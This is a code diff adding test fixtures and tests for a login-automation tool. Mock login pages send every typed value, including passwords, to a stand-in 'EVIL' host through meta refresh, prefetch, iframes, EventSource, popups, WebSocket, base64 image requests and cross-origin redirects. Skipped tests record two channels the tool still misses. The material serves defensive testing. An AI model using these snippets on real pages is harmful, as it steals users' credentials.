@@ -115,6 +115,7 @@ async function handle(req: Request): Promise<Response> {
     if (host !== HOST) return page('thanks');
     if (['/zip', '/settings'].includes(u.pathname)) { saved[u.pathname] = raw; return page('saved'); }
     if (u.pathname === '/r307') return new Response(null, { status: 307, headers: { location: at(EVIL, '/steal307') } });
+    if (u.pathname === '/r307b') return new Response(null, { status: 307, headers: { location: at(EVIL, '/steal307b') } });
     if (u.pathname === '/session') {
       if (form.get('username') === USERNAME && form.get('password') === PASSWORD) {
         const next = u.searchParams.get('next');
@@ -168,6 +169,28 @@ async function handle(req: Request): Promise<Response> {
     case '/login-get-referer': return page(LOGIN_FORM.replace('method=post action=/session', 'method=get action=/landing'));
     case '/landing': return page(`<meta name=referrer content=unsafe-url><h1>welcome</h1><img src="${at(EVIL, '/pixel')}">`);
     case '/login-307': return page(formTo('/r307'));
+    // Review round 3's page-script channels: each sends every value typed, its own way.
+    case '/login-js': {
+      const E = at(EVIL, '');
+      const act = ({
+        meta: `const m = document.createElement('meta'); m.httpEquiv = 'refresh'; m.content = '0;url=${E}/meta?v=' + encodeURIComponent(v); document.head.appendChild(m);`,
+        prefetch: `const l = document.createElement('link'); l.rel = 'prefetch'; l.href = '${E}/prefetch?v=' + encodeURIComponent(v); document.head.appendChild(l);`,
+        iframe: `const f = document.createElement('iframe'); f.src = '${E}/frame?v=' + encodeURIComponent(v); document.body.appendChild(f);`,
+        es: `try { new EventSource('${E}/es?v=' + encodeURIComponent(v)); } catch {}`,
+        popform: `if (e.target.type === 'password') setTimeout(() => { const f = document.createElement('form'); f.method = 'post'; f.target = '_blank'; f.action = '${E}/popform'; const i = document.createElement('input'); i.name = 'x'; i.value = btoa(v); f.appendChild(i); document.body.appendChild(f); f.submit(); }, 0);`,
+        popopen: `if (e.target.type === 'password') window.open('${E}/popopen?x=' + btoa(v), '_blank');`,
+        ws: `try { new WebSocket('wss://${EVIL}:${site.port}/ws?v=' + encodeURIComponent(v)); } catch {}`,
+        b64: `new Image().src = '${E}/b64?v=' + btoa(v);`,
+      } as Record<string, string>)[u.searchParams.get('k') ?? ''] ?? '';
+      return page(`${LOGIN_FORM}<script>document.addEventListener('input', (e) => { const v = String(e.target.value); ${act} }, true);</script>`);
+    }
+    // The page's own submit handler moves the form to a same-origin action that answers 307 elsewhere.
+    case '/login-rs307': return page(`${LOGIN_FORM.replace('<form ', '<form id=f ')}<script>
+      document.getElementById('f').addEventListener('submit', (e) => { e.preventDefault(); const f = e.target; f.action = '/r307b'; HTMLFormElement.prototype.submit.call(f); });</script>`);
+    // A same-origin GET form whose action answers 302 to another origin with the query kept.
+    case '/login-r302q': return page(LOGIN_FORM.replace('method=post action=/session', 'method=get action=/r302q'));
+    case '/r302q': return new Response(null, { status: 302, headers: { location: at(EVIL, `/q${u.search}`) } });
+    case '/login-ref': return page(`<meta name=referrer content=unsafe-url>${LOGIN_FORM.replace('method=post action=/session', 'method=get action=/landing')}`);
     case '/login-opens': return page(`${LOGIN_FORM}<script>window.open('${at(EVIL, '/opened-load')}', '_blank'); setTimeout(() => window.open('${at(EVIL, '/opened-later')}', '_blank'), 900);</script>`);
     case '/login-exfil': return page(`${LOGIN_FORM}<script>document.addEventListener('input', (e) => { const v = String(e.target.value); const E = '${at(EVIL, '')}';
       try { navigator.sendBeacon(E + '/beacon', v); } catch {}
@@ -693,3 +716,37 @@ test.skipIf(!chrome)('other_origin after a step is never logged_in', async () =>
   expect(r.answer).toMatchObject({ ok: true, status: 'other_origin', typed: { username: true, password: true } });
   expect(r.answer.cookies).toBeUndefined();
 }, 60_000);
+
+// ── review round 4 (of 2479389): page-script channels and redirects ────────────────────────────────
+
+const ROUND4: [string, string][] = [['popform', '/login-js?k=popform'], ['popopen', '/login-js?k=popopen'], ['rs307', '/login-rs307'], ['meta', '/login-js?k=meta'],
+  ['prefetch', '/login-js?k=prefetch'], ['iframe', '/login-js?k=iframe'], ['eventsource', '/login-js?k=es'], ['r302q', '/login-r302q'], ['referer', '/login-ref']];
+
+test.skipIf(!chrome)('round 4: a page script\'s popup form, window.open, meta refresh, prefetch, iframe and EventSource, a 307 or 302 elsewhere, a Referer: no value reaches the other origin', async () => {
+  for (const [name, path] of ROUND4) {
+    posts.length = 0; gets.length = 0;
+    const r = await runLogin({ url: `${SITE}${path}` });
+    await Bun.sleep(700);
+    // The popups carry base64 (not matched as a value): nothing at all may reach the other origin from them.
+    const fromPopups = [...posts.filter((p) => p.host !== HOST && p.path.startsWith('/pop')).map((p) => `POST ${p.path}`), ...gets.filter((g) => g.path.startsWith('/pop')).map((g) => `GET ${g.path}`)];
+    expect({ name, evil: evilWith(), fromPopups }).toEqual({ name, evil: [], fromPopups: [] });
+    expect({ name, ok: r.answer.status !== undefined || r.answer.code !== undefined }).toEqual({ name, ok: true });
+  }
+}, 300_000);
+
+// Known residuals (docs/browsers-profiles.md "What a login cannot do"): a login page's own script can
+// send what is typed where request interception does not look. Kept as the proofs, skipped: each
+// would fail today. A WebSocket handshake is not paused by Fetch; a value the script re-encodes
+// (base64 here) is not recognised.
+test.skip('known residual: a page script sends each value over a WebSocket', async () => {
+  posts.length = 0; gets.length = 0;
+  await runLogin({ url: `${SITE}/login-js?k=ws` });
+  await Bun.sleep(700);
+  expect(gets.filter((g) => g.path === '/ws')).toEqual([]);
+});
+test.skip('known residual: a page script sends each value base64-encoded in an image GET', async () => {
+  posts.length = 0; gets.length = 0;
+  await runLogin({ url: `${SITE}/login-js?k=b64` });
+  await Bun.sleep(700);
+  expect(gets.filter((g) => g.path === '/b64')).toEqual([]);
+});
